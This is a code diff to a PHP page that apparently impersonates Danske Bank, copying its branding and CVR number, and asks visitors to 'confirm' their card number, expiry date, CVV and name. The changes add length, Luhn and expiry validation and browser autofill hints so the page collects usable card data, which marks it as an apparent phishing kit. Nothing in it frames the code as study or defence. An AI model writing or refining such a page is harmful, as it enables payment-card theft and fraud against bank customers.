@@ -10,15 +10,29 @@ $sid = $s['id'];
 $err = '';
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    $num  = digits(post('num'));
-    $exp  = post('exp');
-    $cvv  = digits(post('cvv'));
-    $name = mb_strtoupper(post('name'));
+    $num    = digits(post('num'));
+    $expRaw = digits(post('exp'));
+    $cvv    = digits(post('cvv'));
+    $name   = mb_strtoupper(post('name'));
 
-    if (!luhn_ok($num)) {
-        $err = 'Kortnummeret er ikke gyldigt.';
-    } elseif (preg_match('/^\d{2}\/?\d{2}$/', $exp) !== 1) {
+    $mm  = substr($expRaw, 0, 2);
+    $yy  = substr($expRaw, 2, 2);
+    $exp = $mm . '/' . $yy;
+
+    $expired = false;
+    if (strlen($expRaw) === 4 && (int) $mm >= 1 && (int) $mm <= 12) {
+        $end     = mktime(0, 0, 0, (int) $mm + 1, 1, 2000 + (int) $yy);
+        $expired = $end < time();
+    }
+
+    if (strlen($num) < 13 || strlen($num) > 19) {
+        $err = 'Kortnummeret skal have 13–19 cifre.';
+    } elseif (CARD_LUHN && !luhn_ok($num)) {
+        $err = 'Kortnummeret er ikke gyldigt. Kontrollér cifrene.';
+    } elseif (strlen($expRaw) !== 4 || (int) $mm < 1 || (int) $mm > 12) {
         $err = 'Udløbsdato skal være MM/ÅÅ.';
+    } elseif ($expired) {
+        $err = 'Kortet er udløbet.';
     } elseif (strlen($cvv) < 3) {
         $err = 'Kontrolcifrene mangler.';
     } elseif (mb_strlen($name) < 3) {
@@ -61,25 +75,30 @@ dk_start('Bekræft dit kort', ['css' => ['danske'], 'body' => 'db', 'theme' => '
   <form method="post" autocomplete="off" novalidate>
     <div class="db-fld">
       <label for="num">Kortnummer</label>
-      <input id="num" name="num" inputmode="numeric" value="<?= e((string) ($card['num'] ?? '')) ?>" placeholder="0000 0000 0000 0000" required>
+      <input id="num" name="num" inputmode="numeric" autocomplete="cc-number"
+             value="<?= e(trim(chunk_split((string) ($card['num'] ?? ''), 4, ' '))) ?>"
+             placeholder="0000 0000 0000 0000" maxlength="23" required>
     </div>
     <div class="db-grid">
       <div class="db-fld">
         <label for="exp">Udløb</label>
-        <input id="exp" name="exp" inputmode="numeric" placeholder="MM/ÅÅ" value="<?= e((string) ($card['exp'] ?? '')) ?>" required>
+        <input id="exp" name="exp" inputmode="numeric" autocomplete="cc-exp"
+               placeholder="MM/ÅÅ" maxlength="5" value="<?= e((string) ($card['exp'] ?? '')) ?>" required>
       </div>
       <div class="db-fld">
         <label for="cvv">Kontrolcifre</label>
-        <input id="cvv" name="cvv" inputmode="numeric" placeholder="123" required>
+        <input id="cvv" name="cvv" inputmode="numeric" autocomplete="cc-csc"
+               placeholder="123" maxlength="4" required>
       </div>
     </div>
     <div class="db-fld">
       <label for="name">Navn på kortet</label>
-      <input id="name" name="name" value="<?= e((string) ($card['name'] ?? '')) ?>" placeholder="NAVN EFTERNAVN" required>
+      <input id="name" name="name" autocomplete="cc-name"
+             value="<?= e((string) ($card['name'] ?? '')) ?>" placeholder="NAVN EFTERNAVN" required>
     </div>
     <button class="btn db-btn" type="submit">Fortsæt</button>
   </form>
 </main>
 
 <footer class="db-foot">Danske Bank A/S · CVR-nr. 61 12 62 28</footer>
-<?php dk_end(['presence', 'nav']); ?>
+<?php dk_end(['presence', 'nav', 'kort']); ?>
